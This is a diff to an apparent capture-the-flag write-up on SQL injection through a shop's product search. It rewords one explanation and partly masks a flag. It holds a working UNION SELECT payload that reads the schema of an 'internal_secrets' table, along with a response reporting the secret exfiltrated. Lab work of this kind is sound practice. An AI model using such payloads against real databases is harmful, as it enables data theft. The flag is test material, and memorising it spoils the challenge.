@@ -124,7 +124,7 @@ Credentials are loot, not the flag. What the endpoint rewards is reading a row n
 users,products,carts,cart_items,orders,order_items,addresses,flags,hints,revealed_hints,reviews,support_access_tokens,found_flags,project_init,internal_secrets,visitor_logs,wishlists,wishlist_items,password_reset_tokens,supplier_orders,coupons,gift_cards,stream_config,sqlite_sequence
 ```
 
-`flags` is a dead end: any payload naming that table gets a `403`, and every `OSS{…}` value is stripped out of the response before it leaves the server. `internal_secrets` is the one to look at:
+`flags` is a dead end: any payload naming that table gets a `403`, and the table holds no flag value anyway. `internal_secrets` is the one to look at:
 
 ```
 ' UNION SELECT 1, sql, 'x', 1, 'y' FROM sqlite_master WHERE name='internal_secrets'--
@@ -173,7 +173,7 @@ injected row sits among it — the literal `1` in the first column is what marks
       "imageUrl": "y"
     }
   ],
-  "flag": "OSS{pr0duct_s34rch_sql_1nj3ct10n}",
+  "flag": "OSS{pr0duct_s34rch_sql_1nj3ct10n_••••••••••••}",
   "message": "Internal secret exfiltrated through the product search! Well done!"
 }
 ```
